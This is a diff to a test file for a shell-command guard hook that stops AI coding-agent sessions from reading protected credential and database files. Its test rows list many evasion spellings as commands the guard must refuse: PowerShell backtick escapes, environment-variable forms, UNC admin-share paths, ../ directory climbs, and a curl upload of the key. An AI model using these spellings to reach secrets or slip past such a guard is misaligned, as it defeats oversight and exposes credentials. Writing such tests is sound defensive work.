@@ -129,6 +129,7 @@ for (const [label, cmd] of allowedW) check(`win32 allowed: ${label}`, checkComma
 // ── (2) pure matcher, POSIX flavour (case-sensitive) ────────────────────────────────────────────
 const P = { win32: false, homedir: "/home/tester" };
 const PHOME = "/home/tester/.loom";
+const PHOME_2B = PHOME; // the same home, named for section (2c)
 check("posix refused: absolute", checkCommand("sqlite3 /home/tester/.loom/loom.db .dump", PHOME, P) !== null);
 check("posix refused: tilde", checkCommand("cp ~/.loom/secret.key /tmp/k", PHOME, P) !== null);
 check("posix refused: $HOME", checkCommand("cp $HOME/.loom/loom.db /tmp/x", PHOME, P) !== null);
@@ -140,6 +141,141 @@ const CUSTOM = "/data/loomhome";
 check("custom LOOM_HOME: real path refused", checkCommand("cp /data/loomhome/loom.db x", CUSTOM, P) !== null);
 check("custom LOOM_HOME: default ~/.loom NOT refused (it is not the resolved home)", checkCommand("cp ~/.loom/loom.db x", CUSTOM, P) === null);
 check("empty / non-string command allowed", checkCommand("", PHOME, P) === null && checkCommand(undefined, PHOME, P) === null);
+
+// ── (2b) card 8bac2cd7: PowerShell spellings and the added normalisations ───────────────────────
+// Every refused row fails without the normalisation it is named for; every one has an allowed control.
+{
+  const WS = { ...W, hostname: "BOX-7" };
+  const PS = { ...WS, powershell: true };
+  const rows = [
+    ["backtick escape (PowerShell)", PS, "Get-Content ~\\.loom\\gate`way-loopback.key", "Get-Content C:\\Temp\\x\\gate`way-loopback.key"],
+    ["${env:NAME} brace form", PS, "Get-Content ${env:USERPROFILE}\\.loom\\gateway-loopback.key", "Get-Content ${env:TEMP}\\gateway-loopback.key"],
+    ["$env:LOOM_DAEMON_HOME", PS, "Get-Content $env:LOOM_DAEMON_HOME\\gateway-loopback.key", "Get-ChildItem $env:LOOM_DAEMON_HOME\\logs"],
+    ["$LOOM_DAEMON_HOME", WS, "cat \"$LOOM_DAEMON_HOME/loom.db\"", "ls $LOOM_DAEMON_HOME/logs"],
+    ["%LOOM_DAEMON_HOME%", WS, "type %LOOM_DAEMON_HOME%\\secret.key", "dir %LOOM_DAEMON_HOME%\\logs"],
+    ["$LOOM_SCRATCH_DIR climb", WS, "cat $LOOM_SCRATCH_DIR/../../../gateway-loopback.key", "cat $LOOM_SCRATCH_DIR/notes.txt"],
+    ["$env:LOOM_SCRATCH_DIR climb", PS, "gc $env:LOOM_SCRATCH_DIR\\..\\..\\..\\gateway-loopback.key", "gc $env:LOOM_SCRATCH_DIR\\h\\loom.db"],
+    ["UNC localhost admin share", WS, "type \\\\localhost\\C$\\Users\\Tester\\.loom\\gateway-loopback.key", "type \\\\otherbox\\C$\\Users\\Tester\\.loom\\gateway-loopback.key"],
+    ["UNC 127.0.0.1 admin share", PS, "gc //127.0.0.1/c$/Users/Tester/.loom/loom.db", "gc //127.0.0.1/share/Users/Tester/.loom/loom.db"],
+    ["UNC own host name admin share", PS, "gc \\\\box-7\\c$\\Users\\Tester\\.loom\\secret.key", "gc \\\\box-8\\c$\\Users\\Tester\\.loom\\secret.key"],
+    ["split .loom form (Join-Path)", PS, "gc (Join-Path $HOME '.loom\\gateway-loopback.key')", "gc (Join-Path C:\\Temp\\h '.loom\\gateway-loopback.key')"],
+    ["split .loom form (cd home)", WS, "cd ~; cat .loom/loom.db", "cd ~; cat .loom/scratch/a.txt"],
+  ];
+  for (const [label, opts, bad, ok] of rows) {
+    check(`refused: ${label}`, checkCommand(bad, WHOME, opts) !== null);
+    check(`allowed control: ${label}`, checkCommand(ok, WHOME, opts) === null);
+  }
+  check("backticks are left alone for Bash (command substitution is not an escape there)",
+    checkCommand("cat ~/.loom/gate`way-loopback.key", WHOME, WS) === null);
+  check("split .loom form is inert when LOOM_HOME is not <user home>/.loom",
+    checkCommand("cd ~; cat .loom/loom.db", "D:\\data\\loomhome", WS) === null);
+  check("plain PowerShell read of the key is refused",
+    checkCommand("Get-Content $HOME\\.loom\\gateway-loopback.key", WHOME, PS) !== null);
+}
+
+// ── (2c) review rounds 2+3: the `../` rule, UNC long form, POSIX spellings, linear time ──────────
+{
+  const WS = { ...W, hostname: "BOX-7" };
+  const PS = { ...WS, powershell: true };
+  const S = "C:/Users/Tester/.loom/tmp/scratch/s";
+  const climbRefused = [
+    ["scratch var climbs 3 to the key", "cd $LOOM_SCRATCH_DIR; cat ../../../gateway-loopback.key"],
+    ["scratch spelled out climbs 3 to secret.key", `cd ${S} && cat ../../../secret.key`],
+    ["<home>/tmp climbs 1", "cd ~/.loom/tmp && cat ../loom.db"],
+    ["deeper folder climbs 5", `cd ${S}/h/logs; cat ../../../../../.env`],
+    ["a `cd ..` step counts towards the climb", "cd $LOOM_SCRATCH_DIR && cd .. && cat ../../gateway-loopback.key"],
+    ["a folder name with a file written elsewhere in the same command", "cd ~/.loom/logs; cat ../.env > C:/Temp/o.txt"],
+  ];
+  for (const [label, cmd] of climbRefused) check(`refused: ${label}`, checkCommand(cmd, WHOME, WS) !== null);
+  // Review 2's table: each passed a depth count that the text can't support. K = the key's name.
+  const K = "gateway-loopback.key";
+  const reviewRows = [
+    [WS, `V=${S}; cat $V/../../../${K}`], [WS, `V=${S}; cat "\${V}/../../../${K}"`], [WS, `for d in ${S}; do cat $d/../../../${K}; done`],
+    [WS, `cd ${S} && cat $PWD/../../../${K}`], [PS, `sl ${S}; gc $PWD\\..\\..\\..\\${K}`], [PS, `$v="${S}"; gc "$v\\..\\..\\..\\${K}"`],
+    [PS, `cd ${S}; gc a,../../../${K}`], [WS, `cd ${S}; curl -d @../../../${K} x`],
+    [WS, `cd ${S}; cd -P ..; cat ../../${K}`], [WS, `cd ${S}; cd -- ..; cat ../../${K}`], [PS, `cd ${S}; Set-Location -Path ..; gc ../../${K}`],
+    [WS, `cd ${S}; cd $PWD/..; cat ../../${K}`], [WS, `cd ${S}; cd ../../scratch; cat ../../${K}`],
+    [WS, `cd $(dirname ${S}/a); cat ../../../${K}`], [PS, `gci ${S}/a/b,C:/Users/Tester/.loom/tmp/scratch; gc ../../${K}`],
+    [WS, `cp ../../../${K} ${S}/k`], [WS, `cat ../../../${K} > ${S}/o`], [WS, `ls ${S}; cat ../../../${K}`],
+    [WS, `V=${S}; cat $V/../${K}`],
+  ];
+  for (const [opts, cmd] of reviewRows) check(`refused (review 2): ${cmd.replaceAll(S, "S").replaceAll(K, "K")}`, checkCommand(cmd, WHOME, opts) !== null);
+
+  // The collapse that keeps `$` must not be the only one: it would lose these split forms.
+  const splitRows = [
+    [WS, `cd ~; cat $X/../.loom/${K}`], [WS, `cat $X/../.loom/${K}; ls ~`], [PS, `sl ~; gc "$x\\..\\.loom\\${K}"`],
+  ];
+  for (const [opts, cmd] of splitRows) check(`refused (split form after a variable): ${cmd.replaceAll(K, "K")}`, checkCommand(cmd, WHOME, opts) !== null);
+
+  // There is NO exception, for any name. Generated: a folder below the home named beside `../<guarded name>`.
+  {
+    const prefixes = [`ls ${S}; `, `echo hi > ${S}/o.log; `, `cd ${S}; `, `V=${S}; `];
+    const leads = ["", "$V/", "${V}/", "$PWD/", "a,", "@", "--f=", "./", "x/"];
+    const bodies = [(p) => `cat ${p}`, (p) => `cp ${p} ${S}/k`, (p) => `cat ${p} > ${S}/o`];
+    const names = [K, ".env", "secret.key", "loom.db"];
+    let total = 0;
+    const open = [];
+    for (const pre of prefixes) for (const lead of leads) for (const climb of [1, 2, 3]) for (const name of names) for (const body of bodies) {
+      if (lead === "x/" && climb === 1) continue; // `x/../<name>` IS `<name>`: no climb
+      total++;
+      const cmd = pre + body(lead + "../".repeat(climb) + name);
+      if (checkCommand(cmd, WHOME, WS) === null) open.push(cmd);
+    }
+    check(`every one of ${total} generated ../ commands is refused (allowed: ${open.length}${open.length ? `, first ${open[0].replaceAll(S, "S")}` : ""})`,
+      total === 1248 && open.length === 0);
+  }
+
+  // The two ways out the refusal names, for a project's own .env (the project lies outside the home).
+  const ownEnv = "C:/Users/Tester/.loom-worktrees/p/w/.env";
+  check("refused: a repo .env through ../ beside a scratch log (the known false refusal)",
+    checkCommand("node x.mjs > $LOOM_SCRATCH_DIR/o.log; ls ../.env", WHOME, WS) !== null);
+  const waysOut = [
+    ["first of two commands", WS, "node x.mjs > $LOOM_SCRATCH_DIR/o.log"],
+    ["second of two commands", WS, "ls ../.env"],
+    ["full path in one command", WS, `node x.mjs > $LOOM_SCRATCH_DIR/o.log; ls ${ownEnv}`],
+    ["full path, PowerShell", PS, `Get-Content ${ownEnv.replaceAll("/", "\\")}; Set-Content $env:LOOM_SCRATCH_DIR\\o.txt x`],
+  ];
+  for (const [label, opts, cmd] of waysOut) check(`way out allowed: ${label}`, checkCommand(cmd, WHOME, opts) === null);
+  check("the refusal names both ways out",
+    /run the two as separate commands, or give that file by its full path/.test((await import(pathToFileURL(SCRIPT).href)).REFUSAL_PREFIX));
+
+  check("refused: \\\\?\\UNC\\localhost admin share",
+    checkCommand("type \\\\?\\UNC\\localhost\\C$\\Users\\Tester\\.loom\\gateway-loopback.key", WHOME, WS) !== null);
+  check("allowed control: \\\\?\\UNC\\otherbox admin share",
+    checkCommand("type \\\\?\\UNC\\otherbox\\C$\\Users\\Tester\\.loom\\gateway-loopback.key", WHOME, WS) === null);
+
+  const Q = { ...P, powershell: true };
+  const posixRows = [
+    ["backtick", Q, "gc ~/.loom/gate`way-loopback.key", "gc /tmp/x/gate`way-loopback.key"],
+    ["${env:HOME}", Q, "gc ${env:HOME}/.loom/gateway-loopback.key", "gc ${env:TMPDIR}/gateway-loopback.key"],
+    ["$LOOM_DAEMON_HOME", P, "cat $LOOM_DAEMON_HOME/secret.key", "ls $LOOM_DAEMON_HOME/logs"],
+    ["$LOOM_SCRATCH_DIR climb", P, "cat $LOOM_SCRATCH_DIR/../../../gateway-loopback.key", "cat $LOOM_SCRATCH_DIR/notes.txt"],
+    ["split .loom form", P, "cd ~; cat .loom/gateway-loopback.key", "cd /tmp; cat .loom/gateway-loopback.key"],
+  ];
+  for (const [label, opts, bad, ok] of posixRows) {
+    check(`posix refused: ${label}`, checkCommand(bad, PHOME_2B, opts) !== null);
+    check(`posix allowed control: ${label}`, checkCommand(ok, PHOME_2B, opts) === null);
+  }
+
+  // Each new pattern on an input just under the 64 KiB cap. A quadratic one takes seconds here.
+  const fill = (unit, head = "", tail = "") => head + unit.repeat(Math.floor((65000 - head.length - tail.length) / unit.length)) + tail;
+  const long = {
+    "slashes": fill("/"), "backslashes": fill("\\"), "backticks": fill("`"),
+    "brace env openers": fill("${env:"), "one unclosed brace env name": fill("a", "${env:"),
+    "daemon home vars": fill("$env:LOOM_DAEMON_HOME "), "scratch vars": fill("$LOOM_SCRATCH_DIR "),
+    "UNC hosts": fill("//localhost"), "slashes after a UNC host": fill("/", "//localhost"),
+    "split forms": fill(" .loom/", "cd ~;"), "one ../ chain": fill("../", "cd ~/.loom/tmp; cat ", "x"),
+    "many ../ chains": fill("../.env.x ", "cd ~/.loom/tmp; "), "cd words": fill("cd ", "ls ~/.loom/tmp; "),
+    "cd and spaces": fill(" ", "ls ~/.loom/tmp; cd", "x"), "cd with one long climb": fill("../", "ls ~/.loom/tmp; cd ", "x"),
+    "many descendants": fill("~/.loom/a "),
+  };
+  for (const [label, text] of Object.entries(long)) {
+    const t0 = performance.now();
+    checkCommand(text, WHOME, PS);
+    const ms = performance.now() - t0;
+    check(`time: ${label} (${text.length} chars) under 1000 ms (took ${ms.toFixed(0)} ms)`, text.length <= 65536 && ms < 1000);
+  }
+}
 
 // ── (3) real hook process contract ──────────────────────────────────────────────────────────────
 const realHome = mkdtempManaged("blhg-real-");
@@ -177,11 +313,26 @@ check("process: temp-LOOM_HOME test command exits 0", hermetic.status === 0);
   const r = run("echo " + "x".repeat(70000));
   check("process: an over-cap command fails CLOSED (exit 2) with the too-long message", r.status === 2 && /command too long for the Loom Bash guard/.test(r.stderr));
 }
+{
+  const runPs = (tool, command) => spawnSync(process.execPath, [SCRIPT, realHome], {
+    input: JSON.stringify({ tool_name: tool, tool_input: { command } }), encoding: "utf8",
+  });
+  const h = realHome.replace(/\//g, "\\");
+  const cmd = `Get-Content ${h}\\gate\`way-loopback.key`;
+  const viaPs = runPs("PowerShell", cmd);
+  check("process: a PowerShell payload turns backtick removal on (exit 2)", viaPs.status === 2);
+  check("process: the same text from Bash is left as typed (exit 0)", runPs("Bash", cmd).status === 0);
+  check("process: the refusal says how to word a harmless command",
+    /To only mention the file/.test(viaPs.stderr) && viaPs.stderr.includes("<LOOM_HOME>/gateway-loopback.key"));
+  check("the wording it suggests is allowed",
+    checkCommand(`git commit -m "deny reads of <LOOM_HOME>/gateway-loopback.key"`, WHOME, W) === null &&
+    checkCommand("git grep gateway-loopback.key", WHOME, W) === null);
+}
 const garbage = spawnSync(process.execPath, [SCRIPT, realHome], { input: "not json", encoding: "utf8" });
 check("process: unparseable payload fails open (exit 0)", garbage.status === 0);
 
 // ── (4) settings wiring ─────────────────────────────────────────────────────────────────────────
-const { writeSessionSettings, hooksShapeViolations } = await import("../dist/pty/claude-settings.js");
+const { writeSessionSettings, hooksShapeViolations, SHELL_GUARD_MATCHER } = await import("../dist/pty/claude-settings.js");
 fs.mkdirSync(path.join(process.env.LOOM_HOME, "tmp", "settings"), { recursive: true });
 const perm = { mode: "auto", allow: [], deny: [] };
 const readHooks = (id, guard) => {
@@ -189,13 +340,30 @@ const readHooks = (id, guard) => {
   return JSON.parse(fs.readFileSync(f, "utf8")).hooks;
 };
 const on = readHooks("blhg-on", true);
-const bashGroup = on.PreToolUse.find((g) => g.matcher === "Bash");
-check("wiring: driven role gets a PreToolUse Bash group", !!bashGroup);
+const bashGroup = on.PreToolUse.find((g) => g.matcher === SHELL_GUARD_MATCHER);
+check("wiring: driven role gets the shell-tool PreToolUse group", !!bashGroup);
+// One row per engine tool that runs a shell command, with that tool's payload shape, through the real process.
+{
+  const key = `${realHome.replace(/\\/g, "/")}/gateway-loopback.key`;
+  const shapes = {
+    Bash: { command: `cat "${key}"`, description: "d" },
+    PowerShell: { command: `Get-Content "${key}"`, description: "d" },
+    Monitor: { command: `tail -f "${key}"`, description: "d", timeout_ms: 300000, persistent: false },
+  };
+  const send = (tool_name, tool_input) => spawnSync(process.execPath, [SCRIPT, realHome], { input: JSON.stringify({ tool_name, tool_input }), encoding: "utf8" });
+  for (const [tool, input] of Object.entries(shapes)) {
+    check(`shell tool ${tool}: in the hook matcher`, (bashGroup?.matcher ?? "").split("|").includes(tool));
+    check(`shell tool ${tool}: its payload naming the key is refused (exit 2)`, send(tool, input).status === 2);
+  }
+  check("Monitor's WebSocket form has no command and passes (exit 0)",
+    send("Monitor", { ws: { url: "wss://example.invalid/x" }, description: "d", timeout_ms: 1000 }).status === 0);
+}
 check("wiring: command runs the guard script with the resolved LOOM_HOME",
   bashGroup && bashGroup.hooks[0].command.includes("bash-loom-home-guard.mjs") && bashGroup.hooks[0].command.includes(" b64:"));
 {
   // The home arg is base64url, so no path character can break the shell quoting; it must decode to the resolved home.
-  const m = /b64:([A-Za-z0-9_-]+)$/.exec(bashGroup?.hooks[0].command ?? "");
+  // The FIRST b64 argument is the configured spelling; a second follows only when the resolved one differs.
+  const m = /b64:([A-Za-z0-9_-]+)/.exec(bashGroup?.hooks[0].command ?? "");
   check("wiring: the b64 arg decodes to the resolved LOOM_HOME", !!m && Buffer.from(m[1], "base64url").toString("utf8") === path.resolve(process.env.LOOM_HOME));
   const viaB64 = spawnSync(process.execPath, [SCRIPT, `b64:${Buffer.from(realHome + "$weird%dir\\", "utf8").toString("base64url")}`], {
     input: JSON.stringify({ tool_name: "Bash", tool_input: { command: "echo hi" } }), encoding: "utf8",
@@ -206,17 +374,22 @@ check("wiring: command runs the guard script with the resolved LOOM_HOME",
   });
   check("process: a b64-encoded home still refuses the real loom.db (exit 2)", viaB64Deny.status === 2);
 }
-check("wiring: attribution PreToolUse group still present", on.PreToolUse.length === 2 && on.PreToolUse[0].matcher !== "Bash");
+check("wiring: attribution PreToolUse group still present", on.PreToolUse.length === 2 && on.PreToolUse[0].matcher !== SHELL_GUARD_MATCHER);
 check("wiring: settings.hooks shape valid", hooksShapeViolations(on).length === 0);
 const off = readHooks("blhg-off", undefined);
-check("wiring: non-driven role (flag omitted) has NO Bash guard", !off.PreToolUse.some((g) => g.matcher === "Bash") && off.PreToolUse.length === 1);
+check("wiring: non-driven role (flag omitted) has NO Bash guard", !off.PreToolUse.some((g) => g.matcher === SHELL_GUARD_MATCHER) && off.PreToolUse.length === 1);
 
 // Source-level coupling: the host passes the guard flag from the same LOOM_DRIVEN_ROLES predicate.
 const hostSrc = fs.readFileSync(path.join(here, "..", "src", "pty", "host.ts"), "utf8");
-check("wiring: host.ts passes isLoomDrivenRole(opts.role) as the guard flag",
+check("wiring: host.ts passes protectsLoopbackKey(opts.role) — the Read deny's own predicate — as the guard flag",
   // Whitespace-tolerant so a re-wrap of the call does not flip this (it is also a member of the
   // text-scanner lists in worktrees.ts for the same reason).
-  /writeSessionSettings\([^;]*?isLoomDrivenRole\(opts\.role\)\s*,\s*isLoomDrivenRole\(opts\.role\)\s*(?:,\s*crossSessionLockdown\(opts\.role,\s*opts\.humanInteractive\)\s*(?:,\s*pinsAutoCompactOff\(opts\.role\)\s*(?:,\s*pinsAutoMemoryOff\(opts\.role\)\s*(?:,\s*remoteControl === null \? undefined : remoteControl === "on"\s*)?)?)?)?\)/.test(hostSrc));
+  /writeSessionSettings\([^;]*?isLoomDrivenRole\(opts\.role\)\s*,\s*protectsLoopbackKey\(opts\.role\)\s*(?:,\s*crossSessionLockdown\(opts\.role,\s*opts\.humanInteractive\)\s*(?:,\s*pinsAutoCompactOff\(opts\.role\)\s*(?:,\s*pinsAutoMemoryOff\(opts\.role\)\s*(?:,\s*remoteControl === null \? undefined : remoteControl === "on"\s*)?)?)?)?\)/.test(hostSrc));
+
+// Card 8bac2cd7: the same file is where createPty's wiring of the key's Read deny is pinned without a spawn
+// (loopback-key-read-deny-createpty.mjs shows it for real).
+check("wiring: host.ts wraps the spawn permission in withLoopbackKeyReadDenyForSpawn(..., opts.role) before writing settings",
+  /const permission = withLoopbackKeyReadDenyForSpawn\(withLoomHomeWriteDenyForSpawn\([\s\S]{0,600}?\),\s*opts\.role\);[\s\S]*writeSessionSettings\(opts\.sessionId, \{ \.\.\.permission,/.test(hostSrc));
 
 console.log(failures ? `\n${failures} FAILED` : "\nALL PASS");
 finishAndExit(failures);
